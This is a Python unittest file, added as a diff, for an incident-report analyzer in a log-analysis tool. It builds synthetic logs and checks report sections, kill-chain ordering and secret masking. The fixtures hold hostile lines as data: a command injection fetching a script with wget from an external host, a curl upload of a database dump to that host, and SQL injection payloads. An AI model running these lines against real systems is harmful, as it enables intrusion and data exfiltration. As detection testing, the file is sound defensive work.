@@ -1,0 +1,198 @@
+"""Stage 11.2 (I1-I6): the incident report, from the forest to the trees. Invented fixtures only (documentation
+addresses, example values)."""
+import html
+import json
+import re
+import shutil
+import sys
+import tempfile
+import unittest
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parents[1]
+sys.path.insert(0, str(ROOT))
+sys.path.insert(0, str(ROOT / "tests"))
+
+from test_anomalies import EXT, access, build_case, iso  # noqa: E402
+from test_mapper_stream import stream_copy  # noqa: E402
+
+from voyager import analyzers  # noqa: E402
+
+SECRET = "S3cretValue1"
+KEYDATA = "MIIEowSECRETKEYDATA"
+SLEEPS = [f"/p?id={i}%27%20AND%20SLEEP(5)--" for i in range(25)]
+
+
+def build_chain(src):
+    """build_case, plus: a command injection on web-01 that downloads from EXT, a credential in clear on web-01, an
+    upload to EXT from db-01 (another source), a private key, and 25 distinct SQL injection payloads."""
+    build_case(src)
+    web = Path(src) / "seeds" / "01_ip" / "raw" / "web__access" / "part-0001.jsonl"
+    rows = [access(41, 20, f"/cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh")]
+    rows += [dict(access(41, 6, p), _raw=access(41, 6, p)["_raw"].replace("[x]", f"[x{i}]")) for i, p in enumerate(SLEEPS)]
+    with web.open("a", encoding="utf-8") as f:
+        f.write("".join(json.dumps(r) + "\n" for r in rows))
+    d = Path(src) / "seeds" / "01_ip" / "raw" / "os__shell"
+    d.mkdir(parents=True)
+    (d / "node.json").write_text(json.dumps({"index": "os", "sourcetype": "shell"}), encoding="utf-8")
+    shell = [{"_time": iso(41, 30), "host": "web-01", "index": "os", "sourcetype": "shell",
+              "_raw": f"config db_password={SECRET} loaded"},
+             {"_time": iso(42, 0), "host": "db-01", "index": "os", "sourcetype": "shell",
+              "_raw": f"curl -T /tmp/a.sql ftp://{EXT}/"},
+             {"_time": iso(42, 10), "host": "db-01", "index": "os", "sourcetype": "shell",
+              "_raw": f"-----BEGIN RSA PRIVATE KEY----- {KEYDATA}"}]
+    (d / "part-0001.jsonl").write_text("".join(json.dumps(r) + "\n" for r in shell), encoding="utf-8")
+
+
+class IncidentReportTest(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.tmp = tempfile.mkdtemp()
+        src = Path(cls.tmp) / "src"
+        build_chain(src)
+        cls.ed = Path(cls.tmp) / "case"
+        stream_copy(src, cls.ed)
+        cls.out = Path(cls.tmp) / "out"
+        cls.out.mkdir()
+        cls.an = analyzers.discover(None)["incident"]
+        cls.summary = cls.an.analyze(cls.an.events(cls.ed), cls.out,
+                                     {"title": "Case: Incident report", "entities_dir": str(cls.ed)})
+        raw = (cls.out / "incident_report.html").read_text(encoding="utf-8")
+        cls.html_raw = raw
+        cls.html = html.unescape(re.sub(r"<[^>]+>", " ", raw))
+        cls.html = re.sub(r"[ \t]+", " ", cls.html)
+        cls.md = (cls.out / "incident_report.md").read_text(encoding="utf-8")
+
+    @classmethod
+    def tearDownClass(cls):
+        shutil.rmtree(cls.tmp, ignore_errors=True)
+
+    def both(self):
+        return (("html", self.html), ("md", self.md))
+
+    def test_discovered_with_its_outputs(self):
+        self.assertEqual(self.an.title, "Incident report")
+        self.assertEqual(set(self.an.outputs), {"incident_report.html", "incident_report.md"})
+        self.assertTrue(isinstance(self.summary, dict))
+
+    def test_layers_from_the_forest_to_the_trees(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                pos = [text.find(h) for h in ("Situation", "Chain of phases", "Steps", "Indicators",
+                                              "Recommended actions", "Scope and limits")]
+                self.assertTrue(all(p >= 0 for p in pos), pos)
+                self.assertEqual(pos, sorted(pos))
+
+    def test_situation_names_the_date_the_attack_and_the_entry_point(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                sit = text[text.find("Situation"):text.find("Chain of phases")]
+                self.assertIn("2026-10-21", sit)
+                self.assertIn("SQL injection", sit)
+                self.assertIn("probable entry point", sit.lower())
+                self.assertIn("web-01", sit)
+                # how far it reached: what it most likely triggered, and how each step links on
+                self.assertIn("Command injection", sit)
+                self.assertIn(EXT, sit)
+                self.assertNotIn("1 later step link back", sit)
+
+    def test_volume_in_bytes_not_events(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                self.assertNotIn("50,000,000 events", text)
+                self.assertIn("50.0 MB", text)
+
+    def test_phases_in_kill_chain_order(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                chain = text[text.find("Chain of phases"):text.find("Steps")]
+                order = ["Initial access", "Execution", "Credential access", "Collection and exfiltration",
+                         "Spread and follow-on activity"]
+                pos = [chain.find(p) for p in order]
+                self.assertTrue(all(p >= 0 for p in pos), list(zip(order, pos)))
+                self.assertEqual(pos, sorted(pos))
+
+    def test_links_state_their_evidence(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                steps = text[text.find("Steps"):text.find("Indicators")]
+                # the command injection and the upload both hold EXT: the only "most likely" link
+                self.assertEqual(len(re.findall(r"most likely led to", steps)), 1, steps)
+                line = next(x for x in steps.splitlines() if "most likely led to" in x)
+                self.assertIn(EXT, line)
+                self.assertIn("Command injection", line)
+                # the SQL injection and the command injection share only the host
+                self.assertIn("on the same host web-01", steps)
+                self.assertIn("followed", steps)
+
+    def test_every_payload_decoded_and_none_capped(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                self.assertIn("UNION SELECT password FROM users", text)
+                self.assertIn(f"wget http://{EXT}/x.sh", text)
+                for i in range(25):
+                    self.assertIn(f"/p?id={i}' AND SLEEP(5)--", text)
+                self.assertIn("ET WEB_SERVER SQL Injection Attempt", text)
+
+    def test_credentials_and_keys_masked(self):
+        for name, text in (("html", self.html_raw), ("md", self.md)):
+            with self.subTest(name):
+                self.assertNotIn(SECRET, text)
+                self.assertNotIn(KEYDATA, text)
+                self.assertIn("db_password=", text)
+                self.assertIn("BEGIN RSA PRIVATE KEY", text)
+
+    def test_indicators_listed_without_the_investigated_value(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                ind = text[text.find("Indicators"):text.find("Recommended actions")]
+                self.assertIn(EXT, ind)
+                self.assertIn("db-01", ind)
+                self.assertNotIn("203.0.113.7", ind)
+
+    def test_scope_states_criteria_and_inference(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                scope = text[text.find("Scope and limits"):]
+                self.assertIn("web · access", scope)
+                self.assertIn("UNION SELECT", scope)          # the SQL injection rule's criterion
+                self.assertIn("inferred", scope)
+
+    def test_html_needs_no_script(self):
+        self.assertNotIn("<script", self.html_raw.lower())
+        self.assertIn("<details", self.html_raw)
+
+
+class NoLinkTest(unittest.TestCase):
+    def test_earliest_sign_when_nothing_links(self):
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        src = Path(tmp) / "src"
+        build_case(src)
+        ed = Path(tmp) / "case"
+        stream_copy(src, ed)
+        out = Path(tmp) / "out"
+        out.mkdir()
+        an = analyzers.discover(None)["incident"]
+        an.analyze(an.events(ed), out, {"entities_dir": str(ed)})
+        md = (out / "incident_report.md").read_text(encoding="utf-8")
+        sit = md[md.find("Situation"):md.find("Chain of phases")]
+        self.assertIn("earliest sign", sit)
+        self.assertIn("no link", sit)
+        self.assertNotIn("most likely led to", md)
+
+    def test_empty_store_still_writes_a_report(self):
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        ed = Path(tmp) / "case"
+        ed.mkdir()
+        (ed / "case.json").write_text(json.dumps({"seeds": []}), encoding="utf-8")
+        out = Path(tmp) / "out"
+        out.mkdir()
+        an = analyzers.discover(None)["incident"]
+        an.analyze(an.events(ed), out, {"entities_dir": str(ed)})
+        self.assertIn("No detections", (out / "incident_report.md").read_text(encoding="utf-8"))
+
+
+if __name__ == "__main__":
+    unittest.main()
